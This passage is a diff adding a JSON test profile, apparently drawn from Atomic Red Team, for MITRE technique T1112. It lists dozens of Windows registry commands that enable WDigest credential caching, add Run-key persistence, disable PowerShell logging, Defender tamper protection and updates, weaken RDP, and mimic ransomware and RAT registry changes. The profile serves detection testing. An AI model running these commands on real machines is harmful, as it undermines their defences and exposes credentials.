@@ -1,0 +1,842 @@
+{
+  "profile_id": "profile_t1112",
+  "name": "T1112: Modify Registry",
+  "tactical_phase": "Host Validation",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1112.",
+  "technique_ids": [
+    "T1112"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7,
+    8,
+    9,
+    10,
+    11,
+    12,
+    13,
+    14,
+    15,
+    16,
+    17,
+    18,
+    19,
+    20,
+    21,
+    22,
+    23,
+    24,
+    25,
+    26,
+    27,
+    28,
+    29,
+    30,
+    31,
+    32,
+    33,
+    34,
+    35,
+    36,
+    37,
+    38,
+    39,
+    40,
+    41,
+    42,
+    43,
+    44,
+    45,
+    46,
+    47,
+    48,
+    49,
+    50,
+    51,
+    52,
+    53,
+    54,
+    55,
+    56,
+    57,
+    58,
+    59,
+    60,
+    61,
+    62,
+    63,
+    64,
+    65,
+    66,
+    67,
+    68,
+    69,
+    70,
+    71,
+    72,
+    73,
+    74,
+    75,
+    76,
+    77,
+    78,
+    79,
+    80,
+    81,
+    82,
+    83,
+    84,
+    85,
+    86,
+    87,
+    88,
+    89,
+    90,
+    91,
+    92
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Modify Registry of Current User Profile - cmd",
+      "auto_generated_guid": "1324796b-d0f6-455a-b4ae-21ffee6aa6b9",
+      "executor": "command_prompt",
+      "command": "reg add HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Advanced /t REG_DWORD /v HideFileExt /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Modify Registry of Local Machine - cmd",
+      "auto_generated_guid": "282f929a-6bc5-42b8-bd93-960c3ba35afe",
+      "executor": "command_prompt",
+      "command": "reg add HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /t REG_EXPAND_SZ /v SecurityHealth /d #{new_executable} /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Modify registry to store logon credentials",
+      "auto_generated_guid": "c0413fb5-33e2-40b7-9b6f-60b29f4a7a18",
+      "executor": "command_prompt",
+      "command": "reg add HKLM\\SYSTEM\\CurrentControlSet\\Control\\SecurityProviders\\WDigest /v UseLogonCredential /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Use Powershell to Modify registry to store logon credentials",
+      "auto_generated_guid": "68254a85-aa42-4312-a695-38b7276307f8",
+      "executor": "powershell",
+      "command": "Set-ItemProperty -Force -Path  'HKLM:\\SYSTEM\\CurrentControlSet\\Control\\SecurityProviders\\WDigest' -Name  'UseLogonCredential' -Value '1' -ErrorAction Ignore\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Add domain to Trusted sites Zone",
+      "auto_generated_guid": "cf447677-5a4e-4937-a82c-e47d254afd57",
+      "executor": "powershell",
+      "command": "$key= \"HKCU:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\\ZoneMap\\Domains\\#{bad_domain}\\\"\n$name =\"bad-subdomain\"\nnew-item $key -Name $name -Force\nnew-itemproperty $key$name -Name https -Value 2 -Type DWORD;\nnew-itemproperty $key$name -Name http  -Value 2 -Type DWORD;\nnew-itemproperty $key$name -Name *     -Value 2 -Type DWORD;\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Javascript in registry",
+      "auto_generated_guid": "15f44ea9-4571-4837-be9e-802431a7bfae",
+      "executor": "powershell",
+      "command": "New-ItemProperty \"HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" -Name T1112 -Value \"<script>\"\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Change Powershell Execution Policy to Bypass",
+      "auto_generated_guid": "f3a6cceb-06c9-48e5-8df8-8867a6814245",
+      "executor": "powershell",
+      "command": "Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope LocalMachine\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "BlackByte Ransomware Registry Changes - CMD",
+      "auto_generated_guid": "4f4e2f9f-6209-4fcf-9b15-3b7455706f5b",
+      "executor": "command_prompt",
+      "command": "cmd.exe /c reg add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f\ncmd.exe /c reg add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System /v EnableLinkedConnections /t REG_DWORD /d 1 /f\ncmd.exe /c reg add HKLM\\SYSTEM\\CurrentControlSet\\Control\\FileSystem /v LongPathsEnabled /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "BlackByte Ransomware Registry Changes - Powershell",
+      "auto_generated_guid": "0b79c06f-c788-44a2-8630-d69051f1123d",
+      "executor": "powershell",
+      "command": "New-ItemProperty \"HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\" -Name LocalAccountTokenFilterPolicy -PropertyType DWord -Value 1 -Force\nNew-ItemProperty \"HKLM:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\" -Name EnableLinkedConnections -PropertyType DWord -Value 1 -Force\nNew-ItemProperty \"HKLM:\\SYSTEM\\CurrentControlSet\\Control\\FileSystem\" -Name LongPathsEnabled -PropertyType DWord -Value 1 -Force\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows Registry Tool",
+      "auto_generated_guid": "ac34b0f7-0f85-4ac0-b93e-3ced2bc69bb8",
+      "executor": "command_prompt",
+      "command": "reg add HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\policies\\system /v DisableRegistryTools /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows CMD application",
+      "auto_generated_guid": "d2561a6d-72bd-408c-b150-13efe1801c2a",
+      "executor": "powershell",
+      "command": "New-ItemProperty -Path \"HKCU:\\Software\\Policies\\Microsoft\\Windows\\System\" -Name DisableCMD -Value 1\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows Task Manager application",
+      "auto_generated_guid": "af254e70-dd0e-4de6-9afe-a994d9ea8b62",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\" /v DisableTaskmgr /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows Notification Center",
+      "auto_generated_guid": "c0d6d67f-1f63-42cc-95c0-5fd6b20082ad",
+      "executor": "command_prompt",
+      "command": "reg add HKEY_CURRENT_USER\\SOFTWARE\\Policies\\Microsoft\\Windows\\Explorer /v DisableNotificationCenter /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows Shutdown Button",
+      "auto_generated_guid": "6e0d1131-2d7e-4905-8ca5-d6172f05d03d",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_LOCAL_MACHINE\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\" /v shutdownwithoutlogon /t REG_DWORD /d 0 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows LogOff Button",
+      "auto_generated_guid": "e246578a-c24d-46a7-9237-0213ff86fb0c",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v NoLogOff /t REG_DWORD /d 1 /f\nreg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v StartMenuLogOff /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows Change Password Feature",
+      "auto_generated_guid": "d4a6da40-618f-454d-9a9e-26af552aaeb0",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\" /v DisableChangePassword /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows Lock Workstation Feature",
+      "auto_generated_guid": "3dacb0d2-46ee-4c27-ac1b-f9886bf91a56",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\" /v DisableLockWorkstation /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Activate Windows NoDesktop Group Policy Feature",
+      "auto_generated_guid": "93386d41-525c-4a1b-8235-134a628dee17",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v NoDesktop /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Activate Windows NoRun Group Policy Feature",
+      "auto_generated_guid": "d49ff3cc-8168-4123-b5b3-f057d9abbd55",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v NoRun /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Activate Windows NoFind Group Policy Feature",
+      "auto_generated_guid": "ffbb407e-7f1d-4c95-b22e-548169db1fbd",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v NoFind /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Activate Windows NoControlPanel Group Policy Feature",
+      "auto_generated_guid": "a450e469-ba54-4de1-9deb-9023a6111690",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v NoControlPanel /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Activate Windows NoFileMenu Group Policy Feature",
+      "auto_generated_guid": "5e27bdb4-7fd9-455d-a2b5-4b4b22c9dea4",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v NoFileMenu /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Activate Windows NoClose Group Policy Feature",
+      "auto_generated_guid": "12f50e15-dbc6-478b-a801-a746e8ba1723",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v NoClose /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Activate Windows NoSetTaskbar Group Policy Feature",
+      "auto_generated_guid": "d29b7faf-7355-4036-9ed3-719bd17951ed",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v NoSetTaskbar /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Activate Windows NoTrayContextMenu Group Policy Feature",
+      "auto_generated_guid": "4d72d4b1-fa7b-4374-b423-0fe326da49d2",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v NoTrayContextMenu /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Activate Windows NoPropertiesMyDocuments Group Policy Feature",
+      "auto_generated_guid": "20fc9daa-bd48-4325-9aff-81b967a84b1d",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v NoPropertiesMyDocuments /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Hide Windows Clock Group Policy Feature",
+      "auto_generated_guid": "8023db1e-ad06-4966-934b-b6a0ae52689e",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v HideClock /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Windows HideSCAHealth Group Policy Feature",
+      "auto_generated_guid": "a4637291-40b1-4a96-8c82-b28f1d73e54e",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v HideSCAHealth /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Windows HideSCANetwork Group Policy Feature",
+      "auto_generated_guid": "3e757ce7-eca0-411a-9583-1c33b8508d52",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v HideSCANetwork /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Windows HideSCAPower Group Policy Feature",
+      "auto_generated_guid": "8d85a5d8-702f-436f-bc78-fcd9119496fc",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v HideSCAPower /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Windows HideSCAVolume Group Policy Feature",
+      "auto_generated_guid": "7f037590-b4c6-4f13-b3cc-e424c5ab8ade",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\" /v HideSCAVolume /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Windows Modify Show Compress Color And Info Tip Registry",
+      "auto_generated_guid": "795d3248-0394-4d4d-8e86-4e8df2a2693f",
+      "executor": "command_prompt",
+      "command": "reg  add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Advanced /v ShowInfoTip /t REG_DWORD /d 0 /f\nreg  add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Explorer\\Advanced /v ShowCompColor /t REG_DWORD /d 0 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Windows Powershell Logging Disabled",
+      "auto_generated_guid": "95b25212-91a7-42ff-9613-124aca6845a8",
+      "executor": "command_prompt",
+      "command": "reg  add HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell\\ModuleLogging /v EnableModuleLogging /t REG_DWORD /d 0 /f\nreg  add HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell\\ScriptBlockLogging /v EnableScriptBlockLogging /t REG_DWORD /d 0 /f\nreg  add HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell\\Transcription /v EnableTranscripting /t REG_DWORD /d 0 /f\nreg  add HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell /v EnableScripts /t REG_DWORD /d 0 /f\nreg delete HKCU\\Software\\Policies\\Microsoft\\Windows\\PowerShell /v EnableScripts /f >nul 2>&1\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Windows Add Registry Value to Load Service in Safe Mode without Network",
+      "auto_generated_guid": "1dd59fb3-1cb3-4828-805d-cf80b4c3bbb5",
+      "executor": "command_prompt",
+      "command": "REG ADD \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\SafeBoot\\Minimal\\AtomicSafeMode\" /VE /T REG_SZ /F /D \"Service\"\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Windows Add Registry Value to Load Service in Safe Mode with Network",
+      "auto_generated_guid": "c173c948-65e5-499c-afbe-433722ed5bd4",
+      "executor": "command_prompt",
+      "command": "REG ADD \"HKLM\\SYSTEM\\CurrentControlSet\\Control\\SafeBoot\\Network\\AtomicSafeMode\" /VE /T REG_SZ /F /D \"Service\"\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows Toast Notifications",
+      "auto_generated_guid": "003f466a-6010-4b15-803a-cbb478a314d7",
+      "executor": "command_prompt",
+      "command": "reg add HKEY_CURRENT_USER\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\PushNotifications /v ToastEnabled /t REG_DWORD /d 0 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows Security Center Notifications",
+      "auto_generated_guid": "45914594-8df6-4ea9-b3cc-7eb9321a807e",
+      "executor": "command_prompt",
+      "command": "reg add HKLM\\SOFTWARE\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\ImmersiveShell /v UseActionCenterExperience /t REG_DWORD /d 0 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Suppress Win Defender Notifications",
+      "auto_generated_guid": "c30dada3-7777-4590-b970-dc890b8cf113",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\UX Configuration\" /v Notification_Suppress /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Allow RDP Remote Assistance Feature",
+      "auto_generated_guid": "86677d0e-0b5e-4a2b-b302-454175f9aa9e",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\System\\CurrentControlSet\\Control\\Terminal Server\" /v fAllowToGetHelp /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "NetWire RAT Registry Key Creation",
+      "auto_generated_guid": "65704cd4-6e36-4b90-b6c1-dc29a82c8e56",
+      "executor": "command_prompt",
+      "command": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v NetWire /t REG_SZ  /d \"C:\\Users\\admin\\AppData\\Roaming\\Install\\Host.exe\" /f\nreg add HKCU\\SOFTWARE\\NetWire /v HostId /t REG_SZ /d HostId-kai6Ci /f\nreg add HKCU\\SOFTWARE\\NetWire /v \"Install Date\" /t REG_SZ /d \"2021-08-30 07:17:27\" /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Ursnif Malware Registry Key Creation",
+      "auto_generated_guid": "c375558d-7c25-45e9-bd64-7b23a97c1db0",
+      "executor": "command_prompt",
+      "command": "reg add HKCU\\Software\\AppDataLow\\Software\\Microsoft\\3A861D62-51E0-15700F2219A4 /v comsxRes /t REG_BINARY  /d 72656463616e617279 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Terminal Server Client Connection History Cleared",
+      "auto_generated_guid": "3448824b-3c35-4a9e-a8f5-f887f68bea21",
+      "executor": "command_prompt",
+      "command": "reg delete \"HKEY_CURRENT_USER\\Software\\Microsoft\\Terminal Server Client\\Default\" /va /f\nreg delete \"HKEY_CURRENT_USER\\Software\\Microsoft\\Terminal Server Client\\Servers\" /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows Error Reporting Settings",
+      "auto_generated_guid": "d2c9e41e-cd86-473d-980d-b6403562e3e1",
+      "executor": "command_prompt",
+      "command": "reg add HKLM64\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Reporting /v DisableEnhancedNotifications /t REG_DWORD /d 1 /f\nreg add HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Reporting /v DisableEnhancedNotifications /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "DisallowRun Execution Of Certain Applications",
+      "auto_generated_guid": "71db768a-5a9c-4047-b5e7-59e01f188e84",
+      "executor": "command_prompt",
+      "command": "reg add HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer /v DisallowRun /t REG_DWORD /d 1 /f\nreg add HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\DisallowRun /f /t REG_SZ /v art1 /d \"regedit.exe\"\nreg add HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\DisallowRun /f /t REG_SZ /v art2 /d \"cmd.exe\"\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Enabling Restricted Admin Mode via Command_Prompt",
+      "auto_generated_guid": "fe7974e5-5813-477b-a7bd-311d4f535e83",
+      "executor": "command_prompt",
+      "command": "reg add \"hklm\\system\\currentcontrolset\\control\\lsa\" /f /v DisableRestrictedAdmin /t REG_DWORD /d 0\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Mimic Ransomware - Enable Multiple User Sessions",
+      "auto_generated_guid": "39f1f378-ba8a-42b3-96dc-2a6540cfc1e3",
+      "executor": "command_prompt",
+      "command": "reg add HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Winlogon /t REG_DWORD /v AllowMultipleTSSessions /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Mimic Ransomware - Allow Multiple RDP Sessions per User",
+      "auto_generated_guid": "35727d9e-7a7f-4d0c-a259-dc3906d6e8b9",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\System\\CurrentControlSet\\Control\\Terminal Server\" /v fSingleSessionPerUser /t REG_DWORD /d 0 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Event Viewer Registry Modification - Redirection URL",
+      "auto_generated_guid": "6174be7f-5153-4afd-92c5-e0c3b7cdb5ae",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Event Viewer\" /v MicrosoftRedirectionURL /t REG_SZ /d \"#{redirection_url}\" /f"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Event Viewer Registry Modification - Redirection Program",
+      "auto_generated_guid": "81483501-b8a5-4225-8b32-52128e2f69db",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Event Viewer\" /v MicrosoftRedirectionProgram /t REG_EXPAND_SZ /d \"#{redirection_program}\" /f"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Enabling Remote Desktop Protocol via Remote Registry",
+      "auto_generated_guid": "e3ad8e83-3089-49ff-817f-e52f8c948090",
+      "executor": "command_prompt",
+      "command": "reg add \"hklm\\SYSTEM\\CurrentControlSet\\Control\\Terminal Server\\Winstations\\RDP-Tcp\" /v SecurityLayer /t REG_DWORD /d 0 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Win Defender Notification",
+      "auto_generated_guid": "12e03af7-79f9-4f95-af48-d3f12f28a260",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows Defender Security Center\\Notifications\" /v \"DisableNotifications\" /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows OS Auto Update",
+      "auto_generated_guid": "01b20ca8-c7a3-4d86-af59-059f15ed5474",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\WindowsUpdate\\AU\" /v \"NoAutoUpdate\" /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Disable Windows Auto Reboot for current logon user",
+      "auto_generated_guid": "396f997b-c5f8-4a96-bb2c-3c8795cf459d",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\WindowsUpdate\\AU\" /v \"NoAutoRebootWithLoggedOnUsers\" /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Windows Auto Update Option to Notify before download",
+      "auto_generated_guid": "335a6b15-b8d2-4a3f-a973-ad69aa2620d7",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\WindowsUpdate\\AU\" /v \"AUOptions\" /t REG_DWORD /d 2 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Do Not Connect To Win Update",
+      "auto_generated_guid": "d1de3767-99c2-4c6c-8c5a-4ba4586474c8",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\Windows\\WindowsUpdate\" /v \"DoNotConnectToWindowsUpdateInternetLocations\" /t REG_DWORD /d 1 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Tamper Win Defender Protection",
+      "auto_generated_guid": "3b625eaa-c10d-4635-af96-3eae7d2a2f3c",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Microsoft\\Windows Defender\\Features\" /v \"TamperProtection\" /t REG_DWORD /d 0 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Snake Malware Registry Blob",
+      "auto_generated_guid": "8318ad20-0488-4a64-98f4-72525a012f6b",
+      "executor": "powershell",
+      "command": "$typicalPath = \"HKLM:\\SOFTWARE\\Classes\\.wav\\OpenWithProgIds\"; $randomBytes = New-Object Byte[] 0x1000; (New-Object Random).NextBytes($randomBytes); New-ItemProperty -Path $typicalPath -Name \"AtomicSnake\" -Value $randomBytes -PropertyType Binary -Force | Out-Null\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Allow Simultaneous Download Registry",
+      "auto_generated_guid": "37950714-e923-4f92-8c7c-51e4b6fffbf6",
+      "executor": "command_prompt",
+      "command": "reg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /v \"MaxConnectionsPerServer\" /t REG_DWORD /d 10 /f\nreg add \"HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\" /v \"MaxConnectionsPer1_0Server\" /t REG_DWORD /d 10 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Modify Internet Zone Protocol Defaults in Current User Registry - cmd",
+      "auto_generated_guid": "c88ef166-50fa-40d5-a80c-e2b87d4180f7",
+      "executor": "command_prompt",
+      "command": "reg add \"HKEY_CURRENT_USER\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\\ZoneMap\\ProtocolDefaults\" /v http /t REG_DWORD /d 0 /F\nreg add \"HKEY_CURRENT_USER\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\\ZoneMap\\ProtocolDefaults\" /v https /t REG_DWORD /d 0 /F\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Modify Internet Zone Protocol Defaults in Current User Registry - PowerShell",
+      "auto_generated_guid": "b1a4d687-ba52-4057-81ab-757c3dc0d3b5",
+      "executor": "powershell",
+      "command": "# Set the registry values for http and https to 0\nSet-ItemProperty -Path 'HKCU:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\\ZoneMap\\ProtocolDefaults' -Name 'http' -Value 0\nSet-ItemProperty -Path 'HKCU:\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\\ZoneMap\\ProtocolDefaults' -Name 'https' -Value 0\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
+      "name": "Activities To Disable Secondary Authentication Detected By Modified Registry Value.",
+      "auto_generated_guid": "c26fb85a-fa50-4fab-a64a-c51f5dc538d5",
+      "executor": "command_prompt",
+      "command": "reg add \"HKLM\\SOFTWARE\\Policies\\Microsoft\\SecondaryAuthenticationFactor\" /v \"AllowSecondaryAuthenticationDevice\" /t REG_DWORD /d 0 /f\n"
+    },
+    {
+      "technique_id": "T1112",
+      "technique_name": "Modify Registry",
